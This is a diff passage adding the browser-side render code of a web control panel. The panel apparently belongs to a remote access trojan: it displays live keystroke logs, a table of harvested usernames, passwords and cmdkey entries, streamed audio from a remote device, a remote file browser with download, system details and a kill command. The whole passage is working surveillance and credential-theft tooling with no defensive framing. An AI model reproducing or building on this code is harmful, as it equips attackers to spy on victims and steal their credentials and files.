+    if (m.t === 'audiodev') {
+      const s = $('#audDev');
+      const keep = s.value;
+      s.innerHTML = '';
+      for (const n of (m.d.list || [])) { const o = document.createElement('option'); o.value = n; o.textContent = n; s.appendChild(o); }
+      if (keep) s.value = keep;
+      if (!(m.d.list || []).length) s.innerHTML = '<option value="">no audio device</option>';
+      return;
+    }
+    if (m.t === 'audio' && m.d.pcm) { audioPush(m.d.pcm, m.d.rate); return; }
+    if (m.t === 'keys' && m.d.txt) {
+      const k = $('#keys');
+      k.textContent += m.d.txt;
+      if (k.textContent.length > 400000) k.textContent = k.textContent.slice(-200000);
+      k.scrollTop = k.scrollHeight;
+      $('#kStat').textContent = 'live';
+      return;
+    }
+    if (m.t === 'creds') {
+      creds = m.d.list || [];
+      const t = $('#crtab');
+      t.innerHTML = '';
+      for (const c of creds) {
+        const tr = document.createElement('tr');
+        const a = document.createElement('td');
+        a.className = 'k';
+        a.textContent = c.type;
+        const b = document.createElement('td');
+        b.textContent = c.user || '-';
+        const p = document.createElement('td');
+        p.textContent = c.pass || (c.type === 'cmdkey' ? '' : '-');
+        const r = document.createElement('td');
+        r.className = 'k';
+        r.textContent = c.ref || '';
+        tr.append(a, b, p, r);
+        t.appendChild(tr);
+      }
+      $('#crStat').textContent = creds.length + ' entries';
+      return;
+    }
+    if (m.t === 'printers') {
+      const s = $('#prn');
+      s.innerHTML = '';
+      const l = m.d.list || [];
+      for (const n of l) { const o = document.createElement('option'); o.value = n; o.textContent = n; s.appendChild(o); }
+      if (m.d.def) s.value = m.d.def;
+      if (!l.length) s.innerHTML = '<option value="">no printer</option>';
+      $('#prnStat').textContent = l.length + ' printer(s)';
+      return;
+    }
+    if (m.t === 'out') {
+      const o = $('#out');
+      o.textContent += m.d.txt;
+      o.scrollTop = o.scrollHeight;
+      if (m.d.txt.startsWith('[print]')) $('#prnStat').textContent = m.d.txt.trim();
+      if (m.d.txt.startsWith('[kill]')) $('#sysStat').textContent = 'shutting down';
+      return;
+    }
+    if (m.t === 'sys') {
+      const v = m.d || {};
+      $('#sys').textContent = Object.entries(v).map(([k, x]) => k + ': ' + x).join('\n') + (v.sw ? '\n\nscreen: ' + v.sw + 'x' + v.sh : '');
+      return;
+    }
+    if (m.t === 'ls') {
+      $('#fpath').value = m.d.path;
+      const t = $('#ftab');
+      t.innerHTML = '';
+      for (const r of m.d.rows) {
+        const tr = document.createElement('tr');
+        const nm = document.createElement('td');
+        const base = m.d.path.replace(/[\\/]+$/, '');
+        nm.innerHTML = r.d ? '<a>\uD83D\uDCC1 ' + r.n + '</a>' : '<a>' + r.n + '</a>';
+        nm.firstChild.onclick = () => tx({ t: r.d ? 'ls' : 'get', d: { id: cur, path: base + '\\' + r.n } });
+        const sz = document.createElement('td');
+        sz.className = 'r';
+        sz.textContent = r.d ? '<DIR>' : Math.round(r.s / 1024) + 'K';
+        tr.append(nm, sz);
+        t.appendChild(tr);
+      }
+    }
+  } catch (e) { showErr('render: ' + e.message); }
+}
+
+for (const b of document.querySelectorAll('#tabs button')) b.onclick = () => pane(b.dataset.p);
+conn();
+setInterval(() => { if (ws && ws.readyState === 1) fetch('/health').catch(() => setStat('no server?', 'bad')); }, 10000);
+</script></body></html>
